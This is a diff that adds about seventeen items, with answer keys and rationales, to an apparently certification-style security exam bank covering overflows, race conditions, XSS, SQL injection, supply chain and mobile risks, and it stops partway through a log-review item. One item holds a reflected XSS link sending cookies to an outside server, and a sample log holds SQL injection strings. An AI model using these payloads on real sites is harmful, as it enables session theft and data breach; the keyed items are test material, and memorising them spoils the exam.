@@ -1013,6 +1013,993 @@
         "official:2.3",
         "guide:p16"
       ]
+    },
+    {
+      "id": "2.3-017",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "buffer-overflow",
+      "stem": "A manufacturer's label service on a Linux host crashes whenever a particular print job arrives. The log extract is below.\n\n```\nlabelsvc[2144]: job 7731 received, field=customer_name, length=4096, value=AAAAAAAA...\nlabelsvc[2144]: copying field into name_buf (size 64)\nkernel: labelsvc[2144]: segfault at 41414141 ip 0000000041414141 error 14\n```\n\nWhich vulnerability does the extract MOST strongly indicate?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Buffer overflow",
+          "correct": true,
+          "rationale": "A 4096-byte value was copied into a 64-byte area, and the instruction pointer now holds 41414141, the bytes of the input.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "B",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "Memory injection places code into another running process. Here the service itself overran its own memory when it handled oversized input.",
+          "misconception": "Treats any memory corruption as injection by another process.",
+          "concept": "memory-injection"
+        },
+        {
+          "key": "C",
+          "text": "Race condition",
+          "correct": false,
+          "rationale": "There is no timing element. A single oversized input causes the fault.",
+          "misconception": "Assumes any intermittent crash is a timing problem.",
+          "concept": "race-condition"
+        },
+        {
+          "key": "D",
+          "text": "Malicious update",
+          "correct": false,
+          "rationale": "Nothing suggests the software was changed. The fault follows a specific input.",
+          "misconception": "Assumes unexpected behaviour comes from tampered software.",
+          "concept": "malicious-update"
+        }
+      ],
+      "explanation": "Input far larger than the destination buffer was copied without a length check, and the crash address is made of the input's own bytes. That is the signature of a buffer overflow. Memory injection is the runner-up: it would apply if another process had written code into the service's memory.",
+      "teaching_point": "A crash after oversized input, with the instruction pointer holding input bytes, indicates a buffer overflow.",
+      "reinforcement_example": "A network camera reboots whenever it receives a URL of several thousand characters.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-018",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "race-condition",
+      "stem": "A privileged script on a Linux file server checks that /tmp/report.txt is a regular file owned by the requesting user, then opens it for writing as root. An attacker repeatedly swaps the file for a link to a sensitive system file between those two steps. Which vulnerability is being exploited?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Misconfiguration",
+          "correct": false,
+          "rationale": "A shared temporary folder is a factor, but the underlying flaw is the gap between check and use, which would exist whatever the permissions.",
+          "misconception": "Blames permissions instead of the sequence of operations.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "B",
+          "text": "Buffer overflow",
+          "correct": false,
+          "rationale": "No oversized input or memory overwrite is described.",
+          "misconception": "Assumes any local privilege abuse involves memory corruption.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "C",
+          "text": "Race condition",
+          "correct": true,
+          "rationale": "The state changes between the time of check and the time of use, so the script acts on a check that is no longer true.",
+          "concept": "race-condition"
+        },
+        {
+          "key": "D",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "Nothing is written into another process's memory.",
+          "misconception": "Assumes any root-level abuse involves injected code.",
+          "concept": "memory-injection"
+        }
+      ],
+      "explanation": "The script checks a condition and acts on it later, and the attacker changes the file in the gap. This is a time-of-check to time-of-use race condition. The fix is to make check and use a single atomic action, for example by working on an already-opened file handle.",
+      "teaching_point": "A gap between checking a condition and acting on it can be exploited as a race condition.",
+      "reinforcement_example": "A ticket system checks that a seat is free, and two customers complete the purchase of the same seat in the same moment.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-019",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 3,
+      "concept": "memory-injection",
+      "stem": "A security team wants to detect malicious code that runs inside legitimate processes and never exists as a file on disk. Which tool is BEST suited?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Signature-based antivirus",
+          "correct": false,
+          "rationale": "Signature scanning mainly inspects files. Code that is never written to disk gives it little to match.",
+          "misconception": "Assumes antivirus covers anything that executes."
+        },
+        {
+          "key": "B",
+          "text": "Endpoint detection and response",
+          "correct": true,
+          "rationale": "EDR watches process behaviour and memory activity, so it can spot code running inside a trusted process.",
+          "concept": "memory-injection"
+        },
+        {
+          "key": "C",
+          "text": "File integrity monitoring",
+          "correct": false,
+          "rationale": "File integrity monitoring detects changes to files. Nothing on disk changes here.",
+          "misconception": "Expects file checks to reveal in-memory activity."
+        },
+        {
+          "key": "D",
+          "text": "Host-based firewall",
+          "correct": false,
+          "rationale": "A host firewall restricts connections but does not inspect what code is running in a process.",
+          "misconception": "Assumes blocking traffic identifies injected code."
+        }
+      ],
+      "explanation": "Memory injection hides code inside a trusted process, so file-based tools see nothing. EDR monitors process behaviour and memory, which is where the evidence is. Antivirus and file integrity monitoring are the runners-up and would be better if the malicious code were stored as a file.",
+      "teaching_point": "Code injected into process memory leaves little on disk, so detection relies on behavioural endpoint monitoring.",
+      "reinforcement_example": "A bank finds that a payroll application process is contacting an unknown server although its files are unchanged.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-020",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application",
+        "2.3.supply-chain"
+      ],
+      "type": "single",
+      "style": "best",
+      "difficulty": 3,
+      "concept": "malicious-update",
+      "stem": "A vendor's update is signed with its genuine code-signing certificate, but investigators find that the vendor's build server was compromised and a backdoor was added before signing. Which control would BEST limit harm from a similar update in future?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Verify the update's digital signature before installing",
+          "correct": false,
+          "rationale": "The malicious update carried a valid signature, so this check would have passed.",
+          "misconception": "Believes a valid signature proves the content is safe."
+        },
+        {
+          "key": "B",
+          "text": "Compare the file hash with the one on the vendor's website",
+          "correct": false,
+          "rationale": "The published hash would match the same compromised build.",
+          "misconception": "Believes a matching hash proves the content is safe."
+        },
+        {
+          "key": "C",
+          "text": "Download updates only over HTTPS",
+          "correct": false,
+          "rationale": "HTTPS protects the download in transit. The malicious code was already in the genuine update.",
+          "misconception": "Believes a secure channel protects the content."
+        },
+        {
+          "key": "D",
+          "text": "Deploy updates to a pilot group and monitor them first",
+          "correct": true,
+          "rationale": "A small, monitored group exposes abnormal behaviour before the update reaches everyone.",
+          "concept": "malicious-update"
+        }
+      ],
+      "explanation": "Signature and hash checks prove that an update came from the vendor unchanged, which is no help when the vendor's own pipeline was compromised. Staged deployment with monitoring gives a chance to notice harmful behaviour while few devices are exposed, though it cannot guarantee detection, as some backdoors lie dormant. Signature verification is still worthwhile where an update could be substituted in transit.",
+      "teaching_point": "Staged roll-outs with monitoring limit the impact of a malicious update that passes signature checks.",
+      "reinforcement_example": "A hospital trust installs a new monitoring-agent version on ten non-critical servers for a week before updating the rest.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-021",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 3,
+      "concept": "cross-site-scripting",
+      "stem": "Users of a council's website receive an email link. Following it shows the council's genuine search page, and the script in the link below then sends their session cookie to another server. Nothing is stored on the council's site.\n\n```\nhttps://www.councilservices.example/search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\n```\n\nWhich vulnerability is being exploited?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Reflected cross-site scripting",
+          "correct": true,
+          "rationale": "The site echoes the script from the request back into the page, and it runs in the victim's browser. Only people who open the crafted link are affected.",
+          "concept": "cross-site-scripting"
+        },
+        {
+          "key": "B",
+          "text": "Stored cross-site scripting",
+          "correct": false,
+          "rationale": "Stored XSS saves the script on the server so that every visitor receives it. The script here exists only in the link.",
+          "misconception": "Treats all XSS as stored.",
+          "concept": "cross-site-scripting"
+        },
+        {
+          "key": "C",
+          "text": "SQL injection",
+          "correct": false,
+          "rationale": "The injected code is JavaScript that runs in a browser, not SQL that runs on a database.",
+          "misconception": "Treats any injected input as SQL.",
+          "concept": "sql-injection"
+        },
+        {
+          "key": "D",
+          "text": "Cross-site request forgery",
+          "correct": false,
+          "rationale": "CSRF tricks a browser into sending an unwanted request using the user's session. Here a script runs and steals the cookie.",
+          "misconception": "Confuses script injection with forged requests."
+        }
+      ],
+      "explanation": "The script travels in the request and is reflected into the response, so it is reflected cross-site scripting. Stored XSS is the runner-up and would apply if the script had been saved in something like a comment and served to all visitors. The primary fix is context-aware output encoding, supported by a Content Security Policy.",
+      "teaching_point": "Reflected XSS sends the script in a crafted link, while stored XSS keeps it on the server.",
+      "reinforcement_example": "A university portal echoes a username from the address bar into a welcome banner without encoding it.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-022",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "type": "single",
+      "style": "recall",
+      "difficulty": 1,
+      "concept": "sql-injection",
+      "stem": "Which control BEST prevents SQL injection in a web application's code?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Output encoding",
+          "correct": false,
+          "rationale": "Output encoding prevents injected script from executing in a browser. It does not protect database queries.",
+          "misconception": "Mixes up the defences for XSS and SQL injection.",
+          "concept": "cross-site-scripting"
+        },
+        {
+          "key": "B",
+          "text": "Stack canaries",
+          "correct": false,
+          "rationale": "Stack canaries help detect buffer overflows, not injection into queries.",
+          "misconception": "Applies a memory protection to an input-handling flaw.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "C",
+          "text": "Parameterised queries",
+          "correct": true,
+          "rationale": "The query structure is fixed and input is passed separately as data, so it cannot change the query.",
+          "concept": "sql-injection"
+        },
+        {
+          "key": "D",
+          "text": "Address space layout randomisation",
+          "correct": false,
+          "rationale": "ASLR makes memory exploits harder. It has no effect on how a query is built.",
+          "misconception": "Applies a memory protection to an input-handling flaw.",
+          "concept": "buffer-overflow"
+        }
+      ],
+      "explanation": "Parameterised queries (prepared statements) keep input separate from the SQL statement. Input validation, least-privilege database accounts and a web application firewall add layers, but they do not replace the primary fix.",
+      "teaching_point": "Parameterised queries are the primary defence against SQL injection.",
+      "reinforcement_example": "A council's planning search is rewritten to pass the search term as a bound parameter instead of joining it into the query text.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-023",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "vulnerability-identification",
+      "stem": "A vulnerability scan of a file server returns the extract below.\n\n```\nHost:     FS02 (192.0.2.40)   Role: file server   Last updated: 6 months ago\nFinding:  Remote code execution in the SMB server service, a built-in Windows component\nSeverity: Critical\nExposure: reachable from the corporate network and the guest Wi-Fi\nFix:      Security update available since April, not installed\n```\n\nWhich category of vulnerability does the finding BEST represent?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Web-based",
+          "correct": false,
+          "rationale": "Nothing in the scenario involves a web application or its inputs.",
+          "misconception": "Assumes any remotely exploited flaw is web-related."
+        },
+        {
+          "key": "B",
+          "text": "Hardware",
+          "correct": false,
+          "rationale": "The weakness is in software, not in a physical component or its firmware.",
+          "misconception": "Assumes server compromise implies a hardware flaw."
+        },
+        {
+          "key": "C",
+          "text": "Mobile device",
+          "correct": false,
+          "rationale": "The affected systems are servers, not phones or tablets.",
+          "misconception": "Assumes remote code execution is a mobile threat."
+        },
+        {
+          "key": "D",
+          "text": "OS-based",
+          "correct": true,
+          "rationale": "The flaw is in a network service built into the platform and was left unpatched.",
+          "concept": "os-based-vulnerability"
+        }
+      ],
+      "explanation": "A weakness in a service bundled with the operating system, left open by missing patches, is an OS-based vulnerability. The remedy is timely patching and removal of services that are not needed.",
+      "teaching_point": "Flaws in the operating system and its built-in services are OS-based vulnerabilities, fixed mainly by patching.",
+      "reinforcement_example": "A kernel flaw lets an ordinary user become root on a fleet of Linux build servers that have not been updated.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-024",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.hardware"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 3,
+      "concept": "firmware-vulnerability",
+      "stem": "A manufacturer needs to detect tampering with the UEFI firmware on its laptops before the operating system loads. Which control BEST achieves this?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Endpoint detection and response agent",
+          "correct": false,
+          "rationale": "The agent runs inside the operating system, which loads after the firmware has already run.",
+          "misconception": "Assumes software that monitors the OS can see beneath it."
+        },
+        {
+          "key": "B",
+          "text": "Measured boot with a TPM",
+          "correct": true,
+          "rationale": "Secure Boot verifies boot components, and measured boot records firmware measurements in the TPM, so tampering shows up in attestation or when the TPM withholds the disk key.",
+          "concept": "firmware-vulnerability"
+        },
+        {
+          "key": "C",
+          "text": "Full-disk encryption",
+          "correct": false,
+          "rationale": "Encryption protects data at rest. It does not verify the firmware that starts the machine.",
+          "misconception": "Confuses protecting data with verifying boot integrity."
+        },
+        {
+          "key": "D",
+          "text": "Host-based firewall",
+          "correct": false,
+          "rationale": "A firewall filters network traffic and has no view of the boot process.",
+          "misconception": "Assumes network controls detect local tampering."
+        }
+      ],
+      "explanation": "Firmware runs before and beneath the operating system, so detection has to happen in the boot chain. Secure Boot and measured boot check signatures and record measurements. EDR is the runner-up and works well for threats that run once the operating system is up.",
+      "teaching_point": "Firmware tampering must be detected in the boot process, with Secure Boot and measured boot.",
+      "reinforcement_example": "A laptop's TPM records a changed UEFI measurement, so the disk key is withheld and the device is flagged.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-025",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.hardware"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 3,
+      "concept": "end-of-life",
+      "stem": "A warehouse control system is 20 years old and fully supported by its vendor, but it only speaks an unencrypted protocol and cannot use modern authentication. The business cannot replace it. Which term BEST describes the system?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Legacy",
+          "correct": true,
+          "rationale": "It is old technology the business still depends on, with no modern security features, even though the vendor supports it.",
+          "concept": "legacy-system"
+        },
+        {
+          "key": "B",
+          "text": "End-of-life",
+          "correct": false,
+          "rationale": "End-of-life means the vendor has ended support and patches. This system is still supported, which rules it out.",
+          "misconception": "Assumes an old system must be unsupported.",
+          "concept": "end-of-life"
+        },
+        {
+          "key": "C",
+          "text": "Misconfiguration",
+          "correct": false,
+          "rationale": "The problem is the system's design, not a setting that could be changed.",
+          "misconception": "Treats an outdated design as a settings error.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "D",
+          "text": "Zero-day",
+          "correct": false,
+          "rationale": "No unknown or unpatched flaw is described.",
+          "misconception": "Treats weak design as an undiscovered flaw.",
+          "concept": "zero-day"
+        }
+      ],
+      "explanation": "The system is still supported, so it is not end-of-life, but it relies on outdated technology that cannot meet modern security needs and is hard to replace. That is a legacy system. End-of-life would be the answer if the vendor had stopped issuing updates.",
+      "teaching_point": "Legacy means old but still relied upon, and may be supported; end-of-life means the vendor no longer issues updates.",
+      "reinforcement_example": "A council's parking system uses a 15-year-old controller that the vendor still supports but cannot encrypt its traffic.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-026",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.supply-chain"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "vulnerability-identification",
+      "stem": "A university buys network switches from an unauthorised reseller. Several units contain counterfeit components and altered firmware. Which supply chain vulnerability does this BEST represent?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Software provider",
+          "correct": false,
+          "rationale": "The weakness is in the supplied equipment, not in a vendor's application or library.",
+          "misconception": "Assumes altered firmware makes it a software vendor problem.",
+          "concept": "supply-chain-software-provider"
+        },
+        {
+          "key": "B",
+          "text": "Service provider",
+          "correct": false,
+          "rationale": "No outsourced service is involved. The university bought goods.",
+          "misconception": "Treats any third party as a service provider.",
+          "concept": "supply-chain-service-provider"
+        },
+        {
+          "key": "C",
+          "text": "Hardware provider",
+          "correct": true,
+          "rationale": "The risk comes from physical equipment that was counterfeited or tampered with before delivery.",
+          "concept": "supply-chain-hardware-provider"
+        },
+        {
+          "key": "D",
+          "text": "Malicious update",
+          "correct": false,
+          "rationale": "A malicious update arrives through an update channel after purchase. Here the equipment was altered before delivery.",
+          "misconception": "Treats altered firmware as an update-channel compromise.",
+          "concept": "malicious-update"
+        }
+      ],
+      "explanation": "Counterfeit components and altered firmware in purchased equipment are a hardware provider weakness. Identify the provider by what it supplies. Buying through authorised channels and verifying firmware integrity are the main controls.",
+      "teaching_point": "Identify the supply chain provider by what it supplies: hardware, software or a service.",
+      "reinforcement_example": "A retailer receives point-of-sale terminals with an extra chip fitted in transit.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-027",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.supply-chain"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "vulnerability-identification",
+      "stem": "A vendor ships its product with an open-source library that has a published critical flaw. The vendor has not updated the library, so every customer's installation is exposed. Which supply chain vulnerability does this BEST represent?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Hardware provider",
+          "correct": false,
+          "rationale": "No physical equipment is involved.",
+          "misconception": "Assumes any product from a vendor carries hardware risk.",
+          "concept": "supply-chain-hardware-provider"
+        },
+        {
+          "key": "B",
+          "text": "Service provider",
+          "correct": false,
+          "rationale": "The customers installed the product themselves. The vendor does not run a service for them.",
+          "misconception": "Treats a vendor as a service provider.",
+          "concept": "supply-chain-service-provider"
+        },
+        {
+          "key": "C",
+          "text": "Zero-day",
+          "correct": false,
+          "rationale": "A zero-day is a flaw not yet known to the vendor or without a patch. This flaw is already published.",
+          "misconception": "Treats any serious flaw as a zero-day.",
+          "concept": "zero-day"
+        },
+        {
+          "key": "D",
+          "text": "Software provider",
+          "correct": true,
+          "rationale": "The weakness is inherited from third-party code embedded in the vendor's product.",
+          "concept": "supply-chain-software-provider"
+        }
+      ],
+      "explanation": "A vulnerable component inside a vendor's product is a software provider weakness: customers inherit the flaw without having chosen the library. Keeping track of the components inside the software you run, and pressing the vendor to update them, are the main responses.",
+      "teaching_point": "Vulnerable components embedded in a vendor's product are a software provider supply chain weakness.",
+      "reinforcement_example": "A dozen applications at a logistics firm all embed the same outdated logging library from their respective vendors.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-028",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.virtualisation-cloud"
+      ],
+      "type": "single",
+      "style": "best",
+      "difficulty": 3,
+      "concept": "vm-escape",
+      "stem": "A virtualisation host runs an internet-facing test VM and the payroll VM. The vendor advisory below applies to it.\n\n```\nAdvisory:   HV-2026-014\nComponent:  virtual network adapter driver in the hypervisor\nImpact:     code in a guest can run on the host\nStatus:     exploit published; patch not yet available\nAffected:   all hosts running hypervisor 7.2 or earlier\nWorkaround: none published\n```\n\nWhich interim step BEST limits the impact?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Patch the guest operating systems",
+          "correct": false,
+          "rationale": "The flaw is in the hypervisor, so updating the guests does not close it.",
+          "misconception": "Assumes guest patching fixes a host-level flaw."
+        },
+        {
+          "key": "B",
+          "text": "Place the two workloads on separate servers",
+          "correct": true,
+          "rationale": "If a guest escapes, it reaches only the workloads on its own host, so sensitive systems are kept apart from exposed ones.",
+          "concept": "vm-escape"
+        },
+        {
+          "key": "C",
+          "text": "Encrypt the guest disks",
+          "correct": false,
+          "rationale": "Encryption protects data at rest, but a process running on the host can reach decrypted data in use.",
+          "misconception": "Assumes disk encryption stops an attacker with host-level control."
+        },
+        {
+          "key": "D",
+          "text": "Take regular snapshots of both guests",
+          "correct": false,
+          "rationale": "Snapshots help recovery after damage but do not stop a guest reaching the host.",
+          "misconception": "Confuses recovery with isolation."
+        }
+      ],
+      "explanation": "VM escape defeats the isolation between guests and the host. Until the hypervisor is patched, keeping workloads of different trust levels on different hosts limits what an escape can reach. Patching the guests is the runner-up, but it would only help if the flaw were in the guest operating system.",
+      "teaching_point": "Separate workloads of different trust levels onto different hosts to limit the effect of a VM escape.",
+      "reinforcement_example": "A cloud customer places its internet-facing web tier and its database tier in different accounts and on different dedicated hosts.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-029",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.crypto-misconfig"
+      ],
+      "type": "multi",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "misconfiguration",
+      "select": 2,
+      "stem": "A review of a charity's donation portal produces the findings below. Which TWO are misconfigurations rather than cryptographic vulnerabilities? (Select TWO.)",
+      "options": [
+        {
+          "key": "A",
+          "text": "Debug mode is left enabled on the production server",
+          "correct": true,
+          "rationale": "An insecure setting in otherwise sound software is a misconfiguration.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "B",
+          "text": "Certificates are signed using SHA-1",
+          "correct": false,
+          "rationale": "SHA-1 is a deprecated algorithm for signatures, which makes this a cryptographic weakness.",
+          "misconception": "Treats any insecure choice as a configuration issue.",
+          "concept": "cryptographic-vulnerability"
+        },
+        {
+          "key": "C",
+          "text": "The payment export folder allows anonymous read access",
+          "correct": true,
+          "rationale": "Overly permissive access is a misconfiguration.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "D",
+          "text": "An encryption key is hard-coded in the source code",
+          "correct": false,
+          "rationale": "Poor key management is a cryptographic vulnerability.",
+          "misconception": "Treats any insecure choice as a configuration issue.",
+          "concept": "cryptographic-vulnerability"
+        },
+        {
+          "key": "E",
+          "text": "Passwords are hashed with unsalted MD5",
+          "correct": false,
+          "rationale": "A fast, unsalted hash is a weak cryptographic choice.",
+          "misconception": "Treats any insecure choice as a configuration issue.",
+          "concept": "cryptographic-vulnerability"
+        }
+      ],
+      "explanation": "Misconfigurations are insecure settings or permissions in systems that may have no flaw of their own, fixed through secure baselines. Cryptographic vulnerabilities concern weak algorithms, protocols, keys and their handling. Debug mode and anonymous read access are settings, while SHA-1 signatures, a hard-coded key and unsalted MD5 are cryptographic weaknesses.",
+      "teaching_point": "Insecure settings are misconfigurations; weak algorithms and key handling are cryptographic vulnerabilities.",
+      "reinforcement_example": "A web server accepting SSL 3.0 is a cryptographic weakness, while leaving its admin page open to the internet is a misconfiguration.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-030",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.mobile"
+      ],
+      "type": "multi",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "side-loading",
+      "select": 2,
+      "stem": "A hospital trust issues company phones to clinical staff. Which TWO controls BEST prevent side loading of unvetted software? (Select TWO.)",
+      "options": [
+        {
+          "key": "A",
+          "text": "Block installation from unknown sources using an MDM policy",
+          "correct": true,
+          "rationale": "The policy removes the setting that lets users install packages from outside the store.",
+          "concept": "side-loading"
+        },
+        {
+          "key": "B",
+          "text": "Require a six-digit screen lock",
+          "correct": false,
+          "rationale": "A screen lock protects against unauthorised physical use, not the source of installed software.",
+          "misconception": "Treats any mobile control as protection against unvetted software."
+        },
+        {
+          "key": "C",
+          "text": "Allow installs only from a managed app store",
+          "correct": true,
+          "rationale": "Restricting installs to vetted sources prevents unvetted packages being added.",
+          "concept": "side-loading"
+        },
+        {
+          "key": "D",
+          "text": "Enforce device encryption",
+          "correct": false,
+          "rationale": "Encryption protects data if the device is lost. It does not control what is installed.",
+          "misconception": "Treats any mobile control as protection against unvetted software."
+        },
+        {
+          "key": "E",
+          "text": "Enable remote wipe",
+          "correct": false,
+          "rationale": "Remote wipe helps after loss or compromise but does not stop installation.",
+          "misconception": "Treats a recovery action as a preventive control."
+        },
+        {
+          "key": "F",
+          "text": "Push a VPN profile to each device",
+          "correct": false,
+          "rationale": "A VPN protects traffic in transit and does not restrict app sources.",
+          "misconception": "Treats network protection as installation control."
+        }
+      ],
+      "explanation": "Side loading means installing software from outside the official store. The preventive controls are the ones that restrict where software can come from: an MDM policy blocking unknown sources and a managed store as the only permitted source. Screen locks, encryption, remote wipe and VPN profiles each protect something else.",
+      "teaching_point": "Prevent side loading by restricting installation sources through MDM and managed stores.",
+      "reinforcement_example": "A retailer's MDM profile removes the unknown-sources option on tablets used for stock checks.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-031",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.zero-day"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 1,
+      "concept": "zero-day",
+      "stem": "Researchers at a bank notice malware that exploits a flaw no vendor has acknowledged, and antivirus signatures do not detect it. Which term BEST describes the flaw?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Zero-day",
+          "correct": true,
+          "rationale": "The flaw is unknown to the vendor, so no patch or signature exists yet.",
+          "concept": "zero-day"
+        },
+        {
+          "key": "B",
+          "text": "End-of-life",
+          "correct": false,
+          "rationale": "End-of-life describes products that no longer receive updates. The product here may be fully supported.",
+          "misconception": "Confuses an unpatched new flaw with an unsupported product.",
+          "concept": "end-of-life"
+        },
+        {
+          "key": "C",
+          "text": "Misconfiguration",
+          "correct": false,
+          "rationale": "The flaw is in the software itself, not in how it was set up.",
+          "misconception": "Assumes any exploited weakness comes from settings.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "D",
+          "text": "Legacy",
+          "correct": false,
+          "rationale": "Nothing says the system is old.",
+          "misconception": "Assumes an undetected flaw must be in old technology.",
+          "concept": "legacy-system"
+        }
+      ],
+      "explanation": "A zero-day is a vulnerability not yet known to the vendor, or with no fix available, that is already being exploited. Signature-based defences struggle because nothing has been published to match.",
+      "teaching_point": "A zero-day is a flaw exploited before the vendor knows about it or can fix it.",
+      "reinforcement_example": "Attackers use an unreported flaw in a PDF reader to infect a law firm, and the vendor first learns of it from the firm's incident report.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-032",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.mobile"
+      ],
+      "type": "single",
+      "style": "best",
+      "difficulty": 3,
+      "concept": "jailbreaking",
+      "stem": "A pharmacy chain lets staff use their own phones for work email. Some staff have rooted their Android phones. Which control BEST protects company data from these devices?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Install a mobile antivirus app",
+          "correct": false,
+          "rationale": "Root access lets malware hide from or disable security apps, so this cannot be relied on.",
+          "misconception": "Assumes a security app is trustworthy on a device the user controls fully."
+        },
+        {
+          "key": "B",
+          "text": "Enforce a six-digit screen lock",
+          "correct": false,
+          "rationale": "A screen lock protects against casual physical access. It does not detect a modified device.",
+          "misconception": "Treats authentication as a defence against device modification."
+        },
+        {
+          "key": "C",
+          "text": "Enforce MDM compliance checks before granting access",
+          "correct": true,
+          "rationale": "Compliance checks flag devices that report a rooted or jailbroken state and withhold access, ideally with hardware-backed attestation.",
+          "concept": "jailbreaking"
+        },
+        {
+          "key": "D",
+          "text": "Disable Bluetooth",
+          "correct": false,
+          "rationale": "Bluetooth is not the weakness here.",
+          "misconception": "Applies an unrelated control."
+        }
+      ],
+      "explanation": "Rooting or jailbreaking removes the sandbox and code-signing protections that mobile security relies on. Because the device is privately owned and may be modified, the company needs a check that decides access: MDM compliance with jailbreak and root detection. Mobile antivirus is the runner-up, but on a rooted device it cannot be relied on.",
+      "teaching_point": "Use MDM compliance and root or jailbreak detection to keep modified devices away from company data.",
+      "reinforcement_example": "A bank's email app refuses to open on an iPhone that the management agent reports as jailbroken.",
+      "refs": [
+        "official:2.3"
+      ],
+      "mock_only": true
+    },
+    {
+      "id": "2.3-pbq03",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "type": "pbq_log",
+      "style": "pbq",
+      "difficulty": 3,
+      "concept": "sql-injection",
+      "stem": "A university's web team asks security to review the student portal's access log after the database server's load spiked. Click the lines that show the attack, then answer the questions.",
+      "log_source": "Web server access log",
+      "log": [
+        "198.51.100.24 - - [21/Oct/2026:09:14:02 +0000] \"GET /portal/home HTTP/1.1\" 200 5312",
+        "198.51.100.31 - - [21/Oct/2026:09:14:20 +0000] \"GET /portal/courses?category=maths HTTP/1.1\" 200 4312",
+        "203.0.113.58 - - [21/Oct/2026:09:15:41 +0000] \"GET /portal/courses?category=maths' HTTP/1.1\" 500 1204",
+        "203.0.113.58 - - [21/Oct/2026:09:15:55 +0000] \"GET /portal/courses?category=maths'+OR+'1'='1 HTTP/1.1\" 200 98544",
+        "198.51.100.77 - - [21/Oct/2026:09:16:10 +0000] \"GET /portal/search?q=O%27Brien+bursary HTTP/1.1\" 200 2890",
+        "203.0.113.58 - - [21/Oct/2026:09:16:32 +0000] \"GET /portal/courses?category=maths'+UNION+SELECT+username,password+FROM+staff-- HTTP/1.1\" 200 7340",
+        "198.51.100.24 - - [21/Oct/2026:09:16:48 +0000] \"GET /static/css/site.css HTTP/1.1\" 304 0",
+        "198.51.100.31 - - [21/Oct/2026:09:17:03 +0000] \"POST /portal/login HTTP/1.1\" 302 0",
+        "198.51.100.77 - - [21/Oct/2026:09:17:30 +0000] \"GET /portal/timetable?week=42 HTTP/1.1\" 200 6120"
+      ],
+      "flag_lines": [
+        2,
+        3,
+        5
+      ],
